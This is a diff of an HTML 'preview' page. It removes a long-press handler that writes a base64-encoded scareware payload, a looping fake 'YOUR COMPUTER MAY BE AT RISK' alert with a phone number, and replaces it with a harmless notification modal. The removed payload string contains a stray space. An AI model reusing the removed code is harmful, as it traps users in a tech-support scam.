@@ -1,73 +1,89 @@
+```html
 <!DOCTYPE html>
 <html lang="id">
 <head>
   <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Preview Page & Intent Test</title>
-  <style>
-    body {
-      font-family: system-ui, sans-serif;
-      background: #f8f9fa;
-      color: #202124;
-      min-height: 100vh;
-      margin: 0;
-      display: grid;
-      place-content: center;
-      text-align: center;
-    }
-    .button-link {
-      background-color: #0071e3;
-      border: none;
-      color: white;
-      padding: 15px 32px;
-      text-align: center;
-      text-decoration: none;
-      display: inline-block;
-      font-size: 16px;
-      margin: 8px 4px;
-      cursor: pointer;
-      border-radius: 8px;
-      font-weight: 600;
-    }
-    .button-link:hover {
-      background-color: #0077ed;
-    }
-  </style>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Long Press Apple Preview</title>
+  <script src="https://cdn.tailwindcss.com"></script>
 </head>
-<body>
+<body class="bg-slate-50 text-slate-800 min-h-screen flex flex-col items-center justify-center p-4">
 
-  <h2>Preview Page Test</h2>
-  
-  <div>
-    <!-- Tombol 1 dengan tag <a> mengarah ke Apple.com -->
-    <a href="https://www.apple.com" id="goBtn1" class="button-link">go 1</a>
-    
-    <!-- Tombol 2 dengan tag <a> mengarah ke Apple.com -->
-    <a href="https://www.apple.com" id="goBtn2" class="button-link">go 2</a>
+  <div class="max-w-md w-full bg-white rounded-2xl shadow-xl p-8 text-center border border-slate-100">
+    <h1 class="text-2xl font-bold mb-2 text-slate-900">Interactive Preview</h1>
+    <p class="text-slate-500 mb-6 text-sm">Long press or tap the button below to open Apple.com in a new tab while displaying a local notification.</p>
+
+    <!-- Interactive Button / Link -->
+    <a href="https://www.apple.com" target="_blank" id="actionBtn" class="relative inline-block w-full py-4 px-6 bg-blue-600 hover:bg-blue-700 active:bg-blue-800 text-white font-semibold rounded-xl shadow-md transition duration-200 select-none cursor-pointer">
+      Press & Hold / Tap Me
+    </a>
+  </div>
+
+  <!-- Notification / Warning Modal (Hidden by default) -->
+  <div id="notificationModal" class="fixed inset-0 bg-black/50 backdrop-blur-sm flex items-center justify-center p-4 hidden z-50 transition-opacity duration-300">
+    <div class="bg-white rounded-2xl shadow-2xl max-w-sm w-full p-6 text-center transform scale-95 transition-transform duration-300" id="modalContent">
+      <div class="w-12 h-12 rounded-full bg-amber-100 text-amber-600 flex items-center justify-center mx-auto mb-4 text-xl font-bold">⚠️</div>
+      <h3 class="text-lg font-bold text-slate-900 mb-2">Notification Alert</h3>
+      <p class="text-slate-600 text-sm mb-6">Action triggered successfully! External preview opened securely.</p>
+      <button onclick="closeNotification()" class="w-full py-2.5 bg-slate-900 hover:bg-slate-800 text-white font-medium rounded-xl transition">
+        Dismiss
+      </button>
+    </div>
   </div>
 
   <script>
-    var t;
+    const btn = document.getElementById('actionBtn');
+    const modal = document.getElementById('notificationModal');
+    const modalContent = document.getElementById('modalContent');
+    
+    let pressTimer = null;
+    const longPressDuration = 600; // milliseconds for long press
 
-    function triggerPayload(event) {
-      event.preventDefault();
-      t = setInterval('bar()', 1);
+    function showNotification() {
+      modal.classList.remove('hidden');
+      setTimeout(() => {
+        modalContent.classList.remove('scale-95');
+        modalContent.classList.add('scale-100');
+      }, 10);
     }
 
-    // Menambahkan event listener 'contextmenu' untuk long press / klik kanan
-    document.getElementById('goBtn1').addEventListener('contextmenu', triggerPayload);
-    document.getElementById('goBtn2').addEventListener('contextmenu', triggerPayload);
+    function closeNotification() {
+      modalContent.classList.remove('scale-100');
+      modalContent.classList.add('scale-95');
+      setTimeout(() => {
+        modal.classList.add('hidden');
+      }, 200);
+    }
 
-    function bar(){
-      try{
-        throw new Error("Trigger execution");
-      }
-      catch(e){
-        clearInterval(t);
-        setTimeout("document.write(atob('PHN0eWxlPgojYWFhewpwb3NpdGlvbjphYnNvbHV0ZTsKbGVmdDozNSU7Cn0KI2JiYnsKZGlzcGxheTpub25lOwp9Cjwvc3R5bGU+CjxzY3JpcHQ+CmZ1bmN0aW9uIHRlc3QoKXsKYWFhID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoImFhYSIpOwphYWEuc3R5bGUub3BhY2l0eSA9ICcwJzsKYWFhLm9uaW52YWxpZCA9IGZ1bmN0aW9uIChlKSB7CmUudGFyZ2V0LnNldEN1c3RvbVZhbGlkaXR5KCJXQVJOSU5HIVxuWU9VUiBDT01QVVRFUiBNQVkgQkUgQVQgUklTSy5cbkNBTEw6IDgwMC0xMTEtMjIyMiIpOwp9OwpzZXRJbnRlcnZhbCgiZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoJ2JiYicpLmNsaWNrKCkiLDEwMDApOwp9Cjwvc2NyaXB0Pgo8Zm9ybT4KICAgIDxpbnB1dCBwbGFjZWhvbGRlcj0iYWFhIiByZXF1aXJlZCBpZD0iYWFhIiAvPgogICAgPGlucHV0 idD0nYmInIHR5cGU9InN1Ym1pdCIgbmFtZT0ic3VibWl0Ij4KPC9mb3JtPg=='));test()", 100);
+    // Handle touch / mouse start
+    function startPress(e) {
+      // Clear any existing timer
+      if (pressTimer) clearTimeout(pressTimer);
+
+      pressTimer = setTimeout(() => {
+        // Trigger local notification/script without breaking original page state
+        showNotification();
+      }, longPressDuration);
+    }
+
+    // Handle touch / mouse end or cancel
+    function cancelPress() {
+      if (pressTimer) {
+        clearTimeout(pressTimer);
+        pressTimer = null;
       }
     }
+
+    // Event Listeners for Mouse and Touch
+    btn.addEventListener('mousedown', startPress);
+    btn.addEventListener('mouseup', cancelPress);
+    btn.addEventListener('mouseleave', cancelPress);
+
+    btn.addEventListener('touchstart', startPress, { passive: true });
+    btn.addEventListener('touchend', cancelPress);
+    btn.addEventListener('touchcancel', cancelPress);
   </script>
 
 </body>
 </html>
+```
